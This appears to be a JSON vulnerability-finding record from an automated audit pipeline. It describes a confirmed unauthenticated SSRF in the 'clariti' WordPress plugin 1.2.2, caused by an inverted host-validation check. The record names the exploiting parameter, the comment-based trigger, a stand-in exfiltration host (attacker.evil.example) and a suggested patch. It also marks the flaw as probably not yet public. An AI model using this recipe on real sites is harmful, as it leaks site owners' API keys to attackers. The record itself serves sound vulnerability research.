@@ -1,0 +1,74 @@
+{
+  "id": "c30d0645ba104d08",
+  "target": "clariti",
+  "version": "1.2.2",
+  "vuln_class": "ssrf",
+  "finding": "SSRF via wp_remote_post( get_clariti_url(), body => create_jwt($payload) )  [class-notifier.php:448]",
+  "status": "Confirmed",
+  "verdict": "confirmed",
+  "confidence": "high",
+  "severity_hint": "7.1",
+  "file": "inc/class-notifier.php",
+  "line": 409,
+  "code": "get_clariti_url(): elseif ( ! empty($_POST['clariti_api_host']) && ! Admin::is_valid_api_host($_POST['clariti_api_host']) ) { $host = $_POST['clariti_api_host']; }",
+  "source": "manual-diagnosis",
+  "sink": "wp_remote_post( get_clariti_url(), body => create_jwt($payload) )  [class-notifier.php:448]",
+  "guards": [],
+  "engines": [
+    "manual",
+    "dynamic"
+  ],
+  "agreement": true,
+  "rationale": "Inverted host-validation guard: the allowlist Admin::is_valid_api_host() (suffix must be .clariti.com) is NEGATED, so an arbitrary non-clariti host in $_POST['clariti_api_host'] is ACCEPTED while a real clariti host is rejected. On a connected install (secret+api_key set, host option empty = default) any Notifier event firing in the attacker's request (unauth: auto-approved comment -> wp_insert_comment; or author+: transition_post_status) POSTs a JWT carrying the site's Clariti API key to the attacker host. wp_remote_post (not wp_safe_) also permits internal targets.",
+  "diff": "",
+  "verification": [
+    {
+      "verdict": "confirmed",
+      "evidence": "engine3 lab: unauth comment to post 636 with POST clariti_api_host=attacker.evil.example + connected-state options (secret+key set, host empty) + auto-approve. pre_http_request interceptor captured outbound URL=https://attacker.evil.example/wp-hook-v1/ and JWT body whose base64url payload decodes to {\"key\":\"CLARITI_KEY_LEAKME_ABC123\",...} = the site's Clariti API key exfiltrated to the attacker host. Nothing left the lab (interceptor short-circuited).",
+      "escalation_attempted": "CHAINING (I-1..I-5): (1) concrete impact = Clariti API-key disclosure to attacker endpoint -> lifts this above 'blind SSRF' (H-7b concrete-impact gate met). (2) SSRF primitive: wp_remote_post dest fully attacker-controlled incl. internal host:port -> internal POST SSRF, but BLIND (response is not reflected to attacker; H-7b) so no internal read. (3) secret NOT leaked (used only as HMAC key, not in payload) -> cannot forge future JWTs beyond what the key grants at Clariti. (4) no path to RCE/admin on the WP site itself. Net: stays unauth SSRF + API-key disclosure; did not escalate to site takeover. CVSS held at ~7.1 (unauth, C:H on the key, SSRF S:C) rather than inflated.",
+      "method": "escalation"
+    }
+  ],
+  "dynamic": {
+    "verdict": "confirmed",
+    "evidence": "engine3 lab: unauth comment to post 636 with POST clariti_api_host=attacker.evil.example + connected-state options (secret+key set, host empty) + auto-approve. pre_http_request interceptor captured outbound URL=https://attacker.evil.example/wp-hook-v1/ and JWT body whose base64url payload decodes to {\"key\":\"CLARITI_KEY_LEAKME_ABC123\",...} = the site's Clariti API key exfiltrated to the attacker host. Nothing left the lab (interceptor short-circuited).",
+    "escalation_attempted": "CHAINING (I-1..I-5): (1) concrete impact = Clariti API-key disclosure to attacker endpoint -> lifts this above 'blind SSRF' (H-7b concrete-impact gate met). (2) SSRF primitive: wp_remote_post dest fully attacker-controlled incl. internal host:port -> internal POST SSRF, but BLIND (response is not reflected to attacker; H-7b) so no internal read. (3) secret NOT leaked (used only as HMAC key, not in payload) -> cannot forge future JWTs beyond what the key grants at Clariti. (4) no path to RCE/admin on the WP site itself. Net: stays unauth SSRF + API-key disclosure; did not escalate to site takeover. CVSS held at ~7.1 (unauth, C:H on the key, SSRF S:C) rather than inflated.",
+    "method": "escalation"
+  },
+  "patch": "wp_http_validate_url( EXPR ) + host allowlist before the request",
+  "rule_id": "",
+  "wordpress": "",
+  "php": "",
+  "docker_image": "",
+  "plugin_sha256": "",
+  "os": "",
+  "first_seen": "2026-08-20T08:00:04.431135+00:00",
+  "updated_at": "2026-08-20T08:00:37.730265+00:00",
+  "attempts": 2,
+  "history": [
+    {
+      "at": "2026-08-20T08:00:04.462648+00:00",
+      "engine": "dynamic",
+      "verdict": "confirmed",
+      "evidence": "engine3 lab: unauth comment to post 636 with POST clariti_api_host=attacker.evil.example + connected-state options (secret+key set, host empty) + auto-approve. pre_http_request interceptor captured outbound URL=https://attacker.evil.example/wp-hook-v1/ and JWT body whose base64url payload decodes to {\"key\":\"CLARITI_KEY_LEAKME_ABC123\",...} = the site's Clariti API key exfiltrated to the attacker host. Nothing left the lab (interceptor short-circuited)."
+    },
+    {
+      "at": "2026-08-20T08:00:37.730268+00:00",
+      "engine": "engine6-cve",
+      "verdict": "probably_new",
+      "evidence": "QUICK CHECK (search only, source NOT read). NVD knows 15 CVE(s) for 'clariti' and none matches this defect's CWE. NOTE: zero/no-match is a WEAK negative — public advisories rarely name the vulnerable function, so this does not prove novelty. Verify before submitting."
+    }
+  ],
+  "dynamic_verdict": "confirmed",
+  "cve_due_diligence": {
+    "checked_at": "2026-08-20T08:00:37.730255+00:00",
+    "sources": [
+      "nvd"
+    ],
+    "verdict": "probably_new",
+    "depth": "search",
+    "cve": "",
+    "evidence": "QUICK CHECK (search only, source NOT read). NVD knows 15 CVE(s) for 'clariti' and none matches this defect's CWE. NOTE: zero/no-match is a WEAK negative — public advisories rarely name the vulnerable function, so this does not prove novelty. Verify before submitting.",
+    "candidates": []
+  }
+}
